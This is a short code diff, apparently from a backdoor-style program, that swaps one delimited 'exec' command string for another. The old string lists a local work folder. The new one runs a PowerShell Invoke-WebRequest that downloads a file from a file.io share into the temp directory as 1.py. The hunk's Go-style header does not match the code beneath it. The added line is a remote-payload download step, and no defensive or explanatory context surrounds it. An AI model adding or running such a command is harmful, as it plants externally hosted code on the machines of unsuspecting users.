@@ -18,7 +18,7 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`exec`dir e:\users\Common\작업시간관리\`^^_^^"
+     string+="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/N5Qo9q -OutFile %temp%\1.py`^^_^^"
 
 
 
